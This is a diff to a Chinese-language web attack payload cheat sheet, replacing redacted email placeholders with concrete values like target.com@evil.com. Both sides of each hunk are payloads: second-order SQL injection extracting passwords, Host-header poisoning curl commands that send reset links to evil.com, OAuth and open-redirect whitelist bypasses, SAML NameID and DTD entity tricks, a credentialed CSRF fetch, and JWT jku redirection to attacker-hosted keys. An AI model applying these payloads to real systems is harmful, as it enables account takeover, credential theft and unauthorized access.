@@ -1119,7 +1119,7 @@ _存储后触发的SQL注入攻击_
 注册用户名: admin＇ OR ＇1＇=＇1
 (使用全角引号U+FF07，数据库标准化为半角后触发)
 
-注册邮箱: <EMAIL-REDACTED>' UNION SELECT password FROM users WHERE '1'='1
+注册邮箱: test@test.com' UNION SELECT password FROM users WHERE '1'='1
 (邮箱验证通过WAF但存储后在其他查询中拼接触发)
 
 评论内容: \x27 OR 1=1--
@@ -3587,17 +3587,17 @@ _绕过密码重置流程_
 > Host头投毒的多种WAF绕过变体
 ```
 # 标准Host头投毒:
-curl -H "Host: evil.com" -d "email=<EMAIL-REDACTED>" "http://target.com/forgot"
+curl -H "Host: evil.com" -d "email=victim@target.com" "http://target.com/forgot"
 
 # X-Forwarded-Host(常被Web框架信任):
-curl -H "X-Forwarded-Host: evil.com" -d "email=<EMAIL-REDACTED>" "http://target.com/forgot"
+curl -H "X-Forwarded-Host: evil.com" -d "email=victim@target.com" "http://target.com/forgot"
 
 # 多Host头:
-curl -H "Host: target.com" -H "Host: evil.com" -d "email=<EMAIL-REDACTED>" "http://target.com/forgot"
+curl -H "Host: target.com" -H "Host: evil.com" -d "email=victim@target.com" "http://target.com/forgot"
 
 # Host中注入端口:
-curl -H "Host: <EMAIL-REDACTED>" -d "email=<EMAIL-REDACTED>" "http://target.com/forgot"
-curl -H "Host: target.com:evil.com" -d "email=<EMAIL-REDACTED>" "http://target.com/forgot"
+curl -H "Host: target.com@evil.com" -d "email=victim@target.com" "http://target.com/forgot"
+curl -H "Host: target.com:evil.com" -d "email=victim@target.com" "http://target.com/forgot"
 
 # 绝对URL覆盖Host:
 curl "http://target.com/forgot" -H "Host: evil.com" --request-target "http://target.com/forgot"
@@ -3663,10 +3663,10 @@ redirect_uri=http://target.com/callback/..%2f..%2f..%2fevil-page
 
 # 3. 参数注入:
 redirect_uri=http://target.com/callback?next=http://evil.com
-redirect_uri=http://target.com/<EMAIL-REDACTED>
+redirect_uri=http://target.com/callback%23@evil.com
 
 # 4. 端口注入:
-redirect_uri=http://target.com:<EMAIL-REDACTED>/callback
+redirect_uri=http://target.com:8080@evil.com/callback
 
 # 5. URL编码绕过:
 redirect_uri=http://target.com%40evil.com/callback
@@ -3696,15 +3696,15 @@ _platform: linux_
 ```
 # 1. XML编码混淆:
 # 使用CDATA段包裹payload:
-<NameID><![CDATA[<EMAIL-REDACTED>]]></NameID>
+<NameID><![CDATA[admin@target.com]]></NameID>
 
 # 2. DTD定义实体:
-<!DOCTYPE foo [<!ENTITY user "<EMAIL-REDACTED>">]>
+<!DOCTYPE foo [<!ENTITY user "admin@target.com">]>
 <NameID>&user;</NameID>
 
 # 3. XML命名空间混淆:
 <saml:NameID xmlns:saml="urn:oasis:names:tc:SAML:2.0:assertion"
-             xmlns:x="http://evil.com"><EMAIL-REDACTED></saml:NameID>
+             xmlns:x="http://evil.com">admin@target.com</saml:NameID>
 
 # 4. 编码SAMLResponse的不同方式:
 # 标准Base64:
@@ -3721,7 +3721,7 @@ python3 -c "import zlib,base64; print(base64.b64encode(zlib.compress(open('saml.
 - `# 1. XML编码混淆:
 # 使用CDATA段包裹payload:
 <NameID><![CDATA[admin@ta` — XML内容 _value_
-- `<!DOCTYPE foo [<!ENTITY user "<EMAIL-REDACTED>">` — XML声明/实体定义 _tag_
+- `<!DOCTYPE foo [<!ENTITY user "admin@target.com">` — XML声明/实体定义 _tag_
 - `]>
 <NameID>&user;</NameID>
 
@@ -4220,7 +4220,7 @@ application/x-www-form-urlencoded; charset=UTF-8` — 参数与载荷内容 _val
 > 使用FormData发送
 ```
 let formData = new FormData();
-formData.append("data", JSON.stringify({email: "<EMAIL-REDACTED>"}));
+formData.append("data", JSON.stringify({email: "attacker@evil.com"}));
 fetch(url, {method: "POST", body: formData, credentials: "include"});
 ```
 **语法解析：**
@@ -5286,13 +5286,13 @@ _利用JWT Header中的jku(JWK Set URL)或x5u(X.509 URL)参数，将密钥来源
 {"jku": "https://abandoned.target.com/.well-known/jwks.json"}
 
 # URL混淆
-{"jku": "https://<EMAIL-REDACTED>/jwks.json"}
+{"jku": "https://target.com@evil.com/jwks.json"}
 {"jku": "https://evil.com#target.com/jwks.json"}
 {"jku": "https://evil.com/.well-known/jwks.json?.target.com"}
 ```
 **语法解析：**
 - `redirect?url=` — 利用开放重定向跳转到攻击者域名 _technique_
-- `<EMAIL-REDACTED>` — URL用户名混淆——实际访问evil.com _technique_
+- `target.com@evil.com` — URL用户名混淆——实际访问evil.com _technique_
 
 ---
 
@@ -6028,7 +6028,7 @@ _URL跳转漏洞利用_
 > 利用反斜杠在不同解析器中的差异行为、data: URI协议、多斜杠协议相对URL等方式绕过域名白名单验证
 ```
 # 反斜杠技巧:
-/redirect?url=http://<EMAIL-REDACTED>
+/redirect?url=http://attacker.com@target.com
 /redirect?url=//attacker.com
 /redirect?url=/attacker.com
 
@@ -6059,7 +6059,7 @@ https://target.com/redirect?url=https://evil.com\@target.com
 https://target.com/redirect?url=https:\\evil.com
 
 # 路径穿越绕过域名白名单
-https://target.com/redirect?url=https://target.com/<EMAIL-REDACTED>
+https://target.com/redirect?url=https://target.com/..%2f@evil.com
 https://target.com/redirect?url=//evil.com/%2f..%2f
 
 # 协议相对URL
@@ -6075,7 +6075,7 @@ https://target.com/redirect?url=\\evil.com
 ```
 # 片段标识符混淆
 https://target.com/redirect?url=https://target.com#@evil.com
-https://target.com/redirect?url=https://<EMAIL-REDACTED>
+https://target.com/redirect?url=https://target.com%23@evil.com
 
 # 参数污染
 https://target.com/redirect?url=https://target.com&url=https://evil.com
@@ -6093,7 +6093,7 @@ https://target.com/redirect?url=%68%74%74%70%73%3a%2f%2f%65%76%69%6c%2e%63%6f%6d
 > 利用空字节截断URL校验、CRLF注入额外头部、特殊空白字符混淆URL解析
 ```
 # 空字节截断
-https://target.com/redirect?url=https://<EMAIL-REDACTED>
+https://target.com/redirect?url=https://target.com%00@evil.com
 https://target.com/redirect?url=https://evil.com%00.target.com
 
 # 换行符注入
@@ -6106,7 +6106,7 @@ https://target.com/redirect?url=\x09javascript:alert(1)
 ```
 **语法解析：**
 - `# 空字节截断
-https://target.com/redirect?url=https://<EMAIL-REDACTED>
+https://target.com/redirect?url=https://target.com%00@evil.com
 https://target.com/redirect?url=https://evil.com%00.target.com
 
 # 换行符注入
@@ -6130,7 +6130,7 @@ _利用开放重定向漏洞作为跳板将SSRF探测引导到内部网络，绕
 # 利用URL解析库差异
 http://evil.com#@target.com
 http://evil.com\@target.com
-http://<EMAIL-REDACTED>
+http://target.com@evil.com
 
 # 特殊URL格式
 http://evil。com (全角句号)
@@ -6356,7 +6356,7 @@ curl -6 "http://[IPv6_ADDRESS]/" -H "Host: target.com"
 # 4. 源站IP白名单探测:
 # 某些源站配置了仅允许CDN IP访问
 # 尝试伪造CDN的IP:
-curl -H "CF-Connecting-IP: 1.2.3.4" "http://REAL_IP/" -H "Host: target.com"
+curl -H "CF-Connecting-IP: 192.0.2.4" "http://REAL_IP/" -H "Host: target.com"
 curl -H "X-Forwarded-For: CDN_IP" "http://REAL_IP/" -H "Host: target.com"
 ```
 **语法解析：**
